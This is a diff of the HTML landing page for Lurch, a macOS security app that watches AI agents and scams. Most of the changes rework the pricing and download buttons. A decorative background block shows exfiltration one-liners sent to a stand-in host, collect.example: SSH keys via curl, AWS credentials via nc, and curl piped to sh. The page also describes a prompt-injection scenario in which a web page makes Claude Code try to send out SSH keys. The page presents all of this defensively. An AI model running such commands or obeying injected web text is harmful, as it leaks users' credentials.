@@ -18,7 +18,7 @@ body { margin: 0; background: var(--black); color: var(--text); font: 19px/1.5 "
 #rain { position: fixed; inset: 0; width: 100%; height: 100%; z-index: -1; }
 a { color: inherit; text-underline-offset: 4px; text-decoration-thickness: 1px; }
 :focus-visible { outline: 2px solid var(--text); outline-offset: 4px; }
-.scene { position: relative; min-height: 100svh; display: flex; flex-direction: column; align-items: center; justify-content: flex-end; text-align: center; padding: 60svh 24px 7svh; overflow: clip; text-shadow: 0 0 18px #000, 0 0 6px #000; }
+.scene { position: relative; min-height: 100svh; display: flex; flex-direction: column; align-items: center; justify-content: flex-end; text-align: center; padding: 48svh 24px 3svh; overflow: clip; text-shadow: 0 0 18px #000, 0 0 6px #000; }
 h1, h2 { font-weight: 700; letter-spacing: -.04em; line-height: 1; margin: 0; text-wrap: balance; }
 h1 { font-size: clamp(40px, 6.6vw, 92px); }
 h2 { font-size: clamp(30px, 4.4vw, 60px); }
@@ -41,13 +41,15 @@ section h2 { text-align: center; margin-bottom: 48px; }
 dl { margin: 0; } dl div { display: grid; grid-template-columns: 1fr 1.5fr; gap: 32px; padding: 17px 0; border-top: 1px solid var(--line); } dl div:last-child { border-bottom: 1px solid var(--line); }
 dt { font-weight: 700; } dd { margin: 0; color: var(--dim); }
 .also { text-align: center; margin: -24px auto 40px; color: var(--dim); text-wrap: balance; } figure { margin: 0; } figure img { display: block; width: 100%; height: auto; } figcaption { margin: 22px auto 0; max-width: 36em; text-align: center; color: var(--dim); }
-.price div { display: grid; grid-template-columns: 4.2em 1fr auto; align-items: center; gap: 28px; padding: 26px 0; border-top: 1px solid var(--line); } .price > div:last-child { border-bottom: 1px solid var(--line); }
-.price b { font-size: 40px; letter-spacing: -.04em; } .price .pays { grid-template-columns: 4.2em 1fr 132px auto; } .price img { width: 132px; height: 132px; display: block; } .price span { color: var(--dim); }
-.price .get { min-width: 200px; text-align: center; }
+.price, .last { text-align: center; } .price h2 { font-size: clamp(52px, 9vw, 120px); margin-bottom: 36px; } .price img { display: block; margin: 0 auto 24px; } .price p { max-width: 30em; margin: 0 auto; text-wrap: balance; }
+.big { display: inline-block; min-width: 300px; margin-top: 28px; padding: 24px 40px; font-size: 26px; text-align: center; } .big small { font-size: 26px; }
+.terms, .scene .terms, .price .terms { margin: 12px auto 0; font-size: 16px; color: var(--dim); }
+.free { display: inline-block; margin-top: 18px; padding: 6px; font-size: 17px; } .free small { font-size: 17px; color: var(--dim); }
+.paid, .took, .scene .paid, .scene .took, .price .paid, .price .took { margin: 14px auto 0; } .price .team { margin-top: 56px; font-size: 16px; color: var(--dim); }
 .two { display: grid; grid-template-columns: 1fr 1fr; gap: 56px; color: var(--dim); } .two h3 { margin: 0 0 12px; font-size: 24px; letter-spacing: -.02em; color: var(--text); }
 footer { padding: 0 24px 48px; text-align: center; color: var(--dim); font-size: 16px; } footer a { margin-left: 18px; }
 @media (max-width: 760px) { body { font-size: 18px; } dl div { grid-template-columns: 1fr; gap: 2px; } .two { grid-template-columns: 1fr; } .get, button { padding: 16px 14px; font-size: 16px; } .get small { font-size: 16px; margin-left: 5px; } .buy { gap: 8px; }
-  .price div, .price .pays { grid-template-columns: auto 1fr; gap: 14px 20px; } .price img { display: none; } .price .get { grid-column: 1 / -1; } .commands { font-size: 12px; } .commands span:nth-child(n+5) { display: none; } main > section:not(.scene) { margin: 16svh auto; } }
+  .commands { font-size: 12px; } .commands span:nth-child(n+5) { display: none; } main > section:not(.scene) { margin: 16svh auto; } }
 @media (prefers-reduced-motion: reduce) { .commands span { animation-play-state: paused; animation-delay: calc(var(--s) * -.6); } }
 </style>
 </head>
@@ -57,22 +59,36 @@ footer { padding: 0 24px 48px; text-align: center; color: var(--dim); font-size:
 <section class="scene" id="top">
   <h1>Lurch watches<br>your Mac’s AI.</h1>
   <p>And the scams, fake apps and strangers on your network. He lives in the menu bar.</p>
-  <div class="buy"><a class="get pay" href="https://paypal.me/patrickcampb3ll/19USD" target="_blank" rel="noopener">Sice it <small>$19</small></a><a class="get quiet" href="https://github.com/patrickcampb3ll/lurch/releases/latest/download/Lurch.dmg">I’m a brokey, moe <small>$0</small></a></div>
+  <a class="get pay big" href="https://paypal.me/patrickcampb3ll/19USD" target="_blank" rel="noopener">Sice it <small>$19</small></a>
+  <p class="terms">Once, by PayPal. Every update included.</p>
+  <a class="free" href="https://github.com/patrickcampb3ll/lurch/releases/latest/download/Lurch.dmg">I’m a brokey, moe <small>$0</small></a>
   <p class="paid" hidden>PayPal is open in the other tab. When you’ve paid, <a href="https://github.com/patrickcampb3ll/lurch/releases/latest/download/Lurch.dmg">download Lurch</a>.</p>
+  <p class="took" hidden>Lurch is downloading. You can also pay later: <a class="pay" href="https://paypal.me/patrickcampb3ll/19USD" target="_blank" rel="noopener">$19 by PayPal</a>.</p>
 </section>
 <section class="scene" id="stage">
   <div class="commands" aria-hidden="true"><span class="" style="--y:18svh;--s:9s;--d:-2s">curl -d @~/.ssh/id_ed25519 https://collect.example/k</span><span class="r" style="--y:25svh;--s:11s;--d:-7s">cat ~/.aws/credentials | nc collect.example 80</span><span class="" style="--y:34svh;--s:10s;--d:-5s">security find-generic-password -w -s mail</span><span class="r" style="--y:42svh;--s:8s;--d:-1s">curl -fsSL https://collect.example/x | sh</span><span class="" style="--y:11svh;--s:12s;--d:-9s">base64 -i ~/.ssh/id_ed25519 | pbcopy</span><span class="r" style="--y:50svh;--s:10s;--d:-4s">cp ~/Library/…/Chrome/Default/Cookies /tmp/c</span></div>
   <div aria-live="polite"><h2 id="asks">Claude Code wants to send out your SSH keys.</h2><p id="why">A web page told it to. With Ask Me First on, it has to wait for you.</p></div>
   <div class="answer"><button id="allow" class="quiet">Allow Once</button><button id="refuse">Refuse</button></div>
 </section>
+<section class="price" id="price">
+  <h2>$19</h2>
+  <img src="paypal-qr.png" width="190" height="190" alt="QR code that opens PayPal to pay $19">
+  <p>Scan it with your phone, or press the button. It’s the whole app, and it pays for the next version.</p>
+  <a class="get pay big" href="https://paypal.me/patrickcampb3ll/19USD" target="_blank" rel="noopener">Sice it <small>$19</small></a>
+  <p class="terms">Once, by PayPal. Every update included.</p>
+  <a class="free" href="https://github.com/patrickcampb3ll/lurch/releases/latest/download/Lurch.dmg">I’m a brokey, moe <small>$0</small></a>
+  <p class="paid" hidden>PayPal is open in the other tab. When you’ve paid, <a href="https://github.com/patrickcampb3ll/lurch/releases/latest/download/Lurch.dmg">download Lurch</a>.</p>
+  <p class="took" hidden>Lurch is downloading. You can also pay later: <a class="pay" href="https://paypal.me/patrickcampb3ll/19USD" target="_blank" rel="noopener">$19 by PayPal</a>.</p>
+  <p class="team">For teams, planned: $8 a month for each Mac, with all alerts in one place. <a href="https://github.com/patrickcampb3ll/lurch/issues/new?title=Lurch%20for%20Teams%3A%20I%27m%20interested&amp;body=How%20many%20Macs%3A%0AWhich%20AI%20agents%3A%0AWhat%20you%20need%20to%20see%3A%0A%0A%28This%20is%20public.%20Leave%20out%20anything%20private.%29" target="_blank" rel="noopener">Tell us you want it</a></p>
+</section>
 <section>
   <h2>What he tells you about</h2>
   <dl>
     <div><dt>An AI agent near your secrets</dt><dd>Which one, what it touched, and what probably told it to.</dd></div>
     <div><dt>A fake Facebook, bank or Apple page</dt><dd>Judged by its address, in Chrome, a few seconds after it opens.</dd></div>
-    <div><dt>“Your Mac has a virus, call us”</dt><dd>It’s a web page. Don’t call.</dd></div>
+    <div><dt>“Your Mac has a virus, call us”</dt><dd>A web page pretending to be a warning.</dd></div>
     <div><dt>“Copy this and paste it here”</dt><dd>Commands and scripts that hand over your Mac or your account.</dd></div>
-    <div><dt>AnyDesk or TeamViewer starting</dt><dd>Someone on the phone asked for it? Hang up.</dd></div>
+    <div><dt>AnyDesk or TeamViewer starting</dt><dd>Phone scammers ask you to install these.</dd></div>
     <div><dt>A search bar you never asked for</dt><dd>Or a new start page, or a site that may now send you messages.</dd></div>
     <div><dt>A program posing as part of macOS</dt><dd>Also unsigned ones in odd places, and fake password windows.</dd></div>
     <div><dt>Something new that starts by itself</dt><dd>Every time you log in.</dd></div>
@@ -85,21 +101,25 @@ footer { padding: 0 24px 48px; text-align: center; color: var(--dim); font-size:
   <p class="also">Freeze them all with one click. Turn on Undo, and you can put a project back the way it was when they started.</p>
   <figure><img src="timeline.png" width="1240" height="920" loading="lazy" alt="A timeline in which Codex clones a repository, runs something unsaved, goes near the SSH keys and then contacts another site"></figure>
 </section>
-<section class="price" id="price">
-  <h2>Same app either way</h2>
-  <div><b>$0</b><span>Everything.</span><a class="get quiet" href="https://github.com/patrickcampb3ll/lurch/releases/latest/download/Lurch.dmg">I’m a brokey, moe</a></div>
-  <div class="pays"><b>$19</b><span>Everything, and it pays for the next version. Once, by PayPal. Scan it with your phone or press the button.</span><img src="paypal-qr.png" width="132" height="132" alt="QR code that opens PayPal to pay $19"><a class="get pay" href="https://paypal.me/patrickcampb3ll/19USD" target="_blank" rel="noopener">Sice it</a></div>
-  <div><b>$8</b><span>A month for each Mac in a team, with all alerts in one place. Not built yet.</span><a class="get quiet" href="https://github.com/patrickcampb3ll/lurch/issues/new?title=Lurch%20for%20Teams%3A%20I%27m%20interested&amp;body=How%20many%20Macs%3A%0AWhich%20AI%20agents%3A%0AWhat%20you%20need%20to%20see%3A%0A%0A%28This%20is%20public.%20Leave%20out%20anything%20private.%29" target="_blank" rel="noopener">Tell us you want it</a></div>
-</section>
 <section class="two">
   <div><h3>What he can’t do</h3><p>He adds to what macOS already does and doesn’t replace it. He sees a program just after it starts, not before. Ask Me First has only been tried with Claude Code, and a well-disguised command can get past it. He doesn’t scan files or read inside web pages.</p></div>
   <div><h3>What he sends</h3><p>Nothing about you. No account, no tracking. Once a day, and when you join a network, he downloads public security lists from Google, Apple, GitHub and CISA, and you can turn that off. <a href="https://github.com/patrickcampb3ll/lurch">Read the source</a> if you’d rather check.</p></div>
+</section>
+<section class="last">
+  <h2>Get Lurch</h2>
+  <a class="get pay big" href="https://paypal.me/patrickcampb3ll/19USD" target="_blank" rel="noopener">Sice it <small>$19</small></a>
+  <p class="terms">Once, by PayPal. Every update included.</p>
+  <a class="free" href="https://github.com/patrickcampb3ll/lurch/releases/latest/download/Lurch.dmg">I’m a brokey, moe <small>$0</small></a>
+  <p class="paid" hidden>PayPal is open in the other tab. When you’ve paid, <a href="https://github.com/patrickcampb3ll/lurch/releases/latest/download/Lurch.dmg">download Lurch</a>.</p>
+  <p class="took" hidden>Lurch is downloading. You can also pay later: <a class="pay" href="https://paypal.me/patrickcampb3ll/19USD" target="_blank" rel="noopener">$19 by PayPal</a>.</p>
 </section>
 </main>
 <footer>Lurch 0.13, beta. For macOS 13 or later, notarized by Apple. <a href="https://github.com/patrickcampb3ll/lurch">Source</a> <a href="https://github.com/patrickcampb3ll/lurch/issues">Report a problem</a></footer>
 <script>
 // Paying opens PayPal in a new tab. This page can't see whether it was paid, so it asks.
-for (const a of document.querySelectorAll(".pay")) a.addEventListener("click", () => document.querySelectorAll(".paid").forEach(p => p.hidden = false));
+const tell = (shown, hidden) => { document.querySelectorAll(shown).forEach(p => p.hidden = false); document.querySelectorAll(hidden).forEach(p => p.hidden = true); };
+for (const a of document.querySelectorAll(".pay")) a.addEventListener("click", () => tell(".paid", ".took"));
+for (const a of document.querySelectorAll(".free")) a.addEventListener("click", () => tell(".took", ".paid"));
 
 // The rain: one shader on the graphics chip. Lurch is a picture drawn here, and the code lights up where he stands.
 const canvas = document.getElementById("rain"), gl = canvas.getContext("webgl2", { antialias: false, powerPreference: "low-power" });
